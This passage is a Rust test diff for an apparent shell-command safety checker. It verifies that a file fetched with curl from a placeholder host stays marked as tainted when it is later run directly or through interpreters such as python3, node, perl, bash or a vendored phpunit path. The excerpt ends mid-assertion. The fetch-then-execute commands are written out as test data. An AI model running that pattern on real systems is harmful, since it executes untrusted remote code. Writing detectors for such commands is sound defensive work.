@@ -204,15 +204,19 @@ fn file_authority_does_not_hide_syntax_or_analysis_gaps() {
 
 #[test]
 fn downloaded_files_keep_tainted_execution_for_every_file_entry() {
-    for entry in [
-        "./code",
-        "python3 ./code",
-        "node ./code",
-        "perl ./code",
-        "bash ./code",
+    for (entry, source) in [
+        ("./code", "./code"),
+        ("python3 ./code", "./code"),
+        ("node ./code", "./code"),
+        ("perl ./code", "./code"),
+        ("bash ./code", "./code"),
+        ("./vendor/bin/phpunit", "./vendor/bin/phpunit"),
     ] {
         let mut core = ShellQueryCore::new();
-        let download = core.check(request("curl -q -o ./code https://example.test/code", 1));
+        let download = core.check(request(
+            &format!("curl -q -o {source} https://example.test/code"),
+            1,
+        ));
         assert_eq!(download.decision, Decision::Allow, "{download:#?}");
         let result = core.check(request(entry, 2));
         assert_eq!(
